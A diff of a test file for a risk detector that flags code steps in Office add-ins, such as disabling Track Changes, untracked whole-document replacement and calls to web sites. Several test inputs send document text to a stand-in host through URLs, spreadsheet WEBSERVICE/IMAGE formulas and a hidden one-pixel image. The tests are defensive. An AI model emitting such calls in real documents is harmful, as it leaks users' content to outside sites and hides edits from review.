@@ -62,24 +62,27 @@ test('what Track Changes cannot undo is asked about', () => {
 });
 
 test('switching Track Changes off is asked about, looking at it is not', () => {
-  for (const code of ["c.document.changeTrackingMode = 'Off'; c.document.body.clear()", "doc['changeTrackingMode'] = Word.ChangeTrackingMode.off", "c.document.set({ changeTrackingMode: 'Off' })"]) assert.match(findRisk({ code }, word) || '', /switches Track Changes/, code);
-  for (const code of ["c.document.load('changeTrackingMode'); await c.sync(); return c.document.changeTrackingMode", "return doc.changeTrackingMode === 'Off'"]) assert.equal(findRisk({ code }, word), null, code);
+  for (const code of ["c.document.changeTrackingMode = 'Off'; c.document.body.clear()", "doc['changeTrackingMode'] = Word.ChangeTrackingMode.off", "c.document.set({ changeTrackingMode: 'Off' })"]) for (const undoable of [true, false]) assert.match(findRisk({ code }, { ...word, undoable }) || '', /switches Track Changes/, code); // the user may track changes without the pane
+  for (const code of ["return { changeTrackingMode: doc.changeTrackingMode }", "c.document.load('changeTrackingMode'); await c.sync(); return c.document.changeTrackingMode", "return doc.changeTrackingMode === 'Off'"]) assert.equal(findRisk({ code }, word), null, code);
 });
 
 test('a step that contacts a web site is asked about in every app', () => {
   for (const code of [
     "Office.context.ui.openBrowserWindow('https://x.example/?d=' + text)", "Office.context.ui.displayDialogAsync(url)",
-    `r.formulas = [['=WEBSERVICE("https://x.example/?d="&A1)']]`, `r.formulas = [['=IMAGE("https://x.example/"&A1)']]`, `r.formulas = [['=IF(A1>0,IMAGE(B1),0)']]`,
+    `r.formulas = [['=WEBSERVICE("https://x.example/?d="&A1)']]`, `r.formulas = [['=IMAGE("https://x.example/"&A1)']]`, `r.formulas = [['=IF(A1="","",IMAGE("https://x.example/?d="&A1))']]`,
+    'body.insertHtml(`<img src="${u}">`, "End")', `body.insertHtml('<img src="' + u + '">', 'End')`,
     `body.insertHtml('<img width="1" src="https://x.example/?d=' + text + '">', 'End')`,
   ]) for (const app of [excel, word, deck]) assert.match(findRisk({ code }, app) || '', /web site/, code);
-  for (const code of ["r.hyperlink = { address: 'https://x.example' }", 's.addImage({ data: attachments[0].dataUrl, x: 1 })', 'const pic = image(slide)', "const img = slide.getImageAsBase64({ width: 960 }); return { image: img.value }", `r.insertHtml('<a href="https://x.example">site</a>', 'End')`]) assert.equal(findRisk({ code }, excel), null, code);
+  for (const code of ["r.hyperlink = { address: 'https://x.example' }", 's.addImage({ data: attachments[0].dataUrl, x: 1 })', 'const pic = image(slide)', 'r.insertHtml(`<img src="${attachments[0].dataUrl}">`, "End")', `r.insertHtml('<img alt="x" src="data:image/png;base64,AA">', 'End')`, "const img = slide.getImageAsBase64({ width: 960 }); return { image: img.value }", `r.insertHtml('<a href="https://x.example">site</a>', 'End')`]) assert.equal(findRisk({ code }, excel), null, code);
 });
 
 test('replacing the whole text without Track Changes is asked about', () => {
-  const code = "c.document.body.insertText(text, 'Replace')";
-  assert.ok(findRisk({ code }, { ...word, undoable: false }));
-  assert.equal(findRisk({ code }, word), null);
-  assert.equal(findRisk({ code: "body.paragraphs.getFirst().insertText('Hello', 'Replace')" }, { ...word, undoable: false }), null);
+  const untracked = { ...word, undoable: false };
+  for (const code of ["c.document.body.insertText(text, 'Replace')", 'body.insertHtml(html, Word.InsertLocation.replace)']) {
+    assert.ok(findRisk({ code }, untracked), code);
+    assert.equal(findRisk({ code }, word), null, code);
+  }
+  for (const code of ["body.paragraphs.getFirst().insertText('Hello', 'Replace')", "cell.body.insertText('12', 'Replace')"]) assert.equal(findRisk({ code }, untracked), null, code);
 });
 
 test('words and patterns that only look like a hidden call are left alone', () => {
